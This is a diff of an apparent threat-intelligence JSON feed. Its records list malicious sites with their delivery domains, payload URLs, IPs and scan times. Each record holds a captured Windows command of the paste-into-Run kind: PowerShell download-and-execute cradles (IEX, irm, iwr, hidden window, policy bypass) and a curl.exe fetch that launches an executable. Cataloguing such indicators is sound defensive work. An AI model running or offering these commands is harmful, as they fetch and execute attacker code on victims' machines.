@@ -1,5 +1,71 @@
 [
   {
+    "UrlDomain": "beachsandy.com",
+    "DeliveryUrl": [
+      "worktogetherr.com"
+    ],
+    "PayloadUrl": [
+      "https://worktogetherr.com/OT",
+      "https://ocaoaooaevcian.com/h"
+    ],
+    "IP": [
+      "195.179.237.246"
+    ],
+    "Related": [
+      {
+        "Value": "ocaoaooaevcian.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://worktogetherr.com/OT",
+      "https://ocaoaooaevcian.com/h"
+    ],
+    "ReportId": "cmxehngmv05sm0oml3psqwtb3",
+    "ScannedAt": "2026-12-08T09:20:01.552000+00:00"
+  },
+  {
+    "UrlDomain": "securefileproof.date",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://securefileproof.date/xcv/loader.ps1"
+    ],
+    "IP": [
+      "172.67.199.85"
+    ],
+    "Related": [],
+    "Payload": "powershell -nop -w hidden -c \"IEX(New-Object Net.WebClient).DownloadString('https://securefileproof[.]date/xcv/loader.ps1')\" Press Win + R Ctrl + V...",
+    "ResolvedDownloadUrl": [
+      "https://securefileproof.date/xcv/loader.ps1"
+    ],
+    "ReportId": "cmxeh3n9805l80omlgqdh3z3n",
+    "ScannedAt": "2026-12-08T09:04:37.075000+00:00"
+  },
+  {
+    "UrlDomain": null,
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "http://192.168.91.130/payload/win22.txt"
+    ],
+    "IP": [
+      "161.118.211.157",
+      "192.168.91.130"
+    ],
+    "Related": [
+      {
+        "IP": "192.168.91.130",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "powershell -w hidden -ep bypass -c $url='http://192[.]168[.]91[.]130/payload/win22.txt'; iex (iwr $url -UseBasicParsing).Content",
+    "ResolvedDownloadUrl": [
+      "http://192.168.91.130/payload/win22.txt"
+    ],
+    "ReportId": "cmxeh2d9105kj0omlosdul43k",
+    "ScannedAt": "2026-12-08T09:03:37.368000+00:00"
+  },
+  {
     "UrlDomain": "applelegal.co",
     "DeliveryUrl": [
       "worktogetherr.com"
@@ -2464,51 +2530,5 @@
     ],
     "ReportId": "cmx7oxco30ejq0omle7mq08wh",
     "ScannedAt": "2026-12-03T15:09:17.107000+00:00"
-  },
-  {
-    "UrlDomain": "www.sternenwind.info",
-    "DeliveryUrl": [],
-    "PayloadUrl": [
-      "https://gitlab.com/mintrocket36/458c-890c-4e8d57d2de22/-/raw/main/9119-4c70-a883-a628272a8917"
-    ],
-    "IP": [
-      "178.254.11.154"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/mintrocket36/458c-890c-4e8d57d2de22/-/raw/main/9119-4c70-a883-a628272a8917 | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/mintrocket36/458c-890c-4e8d57d2de22/-/raw/main/9119-4c70-a883-a628272a8917"
-    ],
-    "ReportId": "cmx7cmx9h0e220oml17dzc2yb",
-    "ScannedAt": "2026-12-03T09:25:15.183000+00:00"
-  },
-  {
-    "UrlDomain": "diplomathon.in",
-    "DeliveryUrl": [
-      "woodland-furniture.com"
-    ],
-    "PayloadUrl": [
-      "https://woodland-furniture.com"
-    ],
-    "IP": [
-      "148.66.138.153"
-    ],
-    "Related": [
-      {
-        "Value": "iture.com",
-        "Type": "Discovered"
-      }
-    ],
-    "Payload": "$p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"https://woodland-furniture[.]com\"; if (Test-Path $p) { Start-Process $p }; exit",
-    "ResolvedDownloadUrl": [
-      "https://woodland-furniture.com"
-    ],
-    "ReportId": "cmx7c5jcb0dzf0omloahs8wgk",
-    "ScannedAt": "2026-12-03T09:11:43.994000+00:00"
   }
 ]
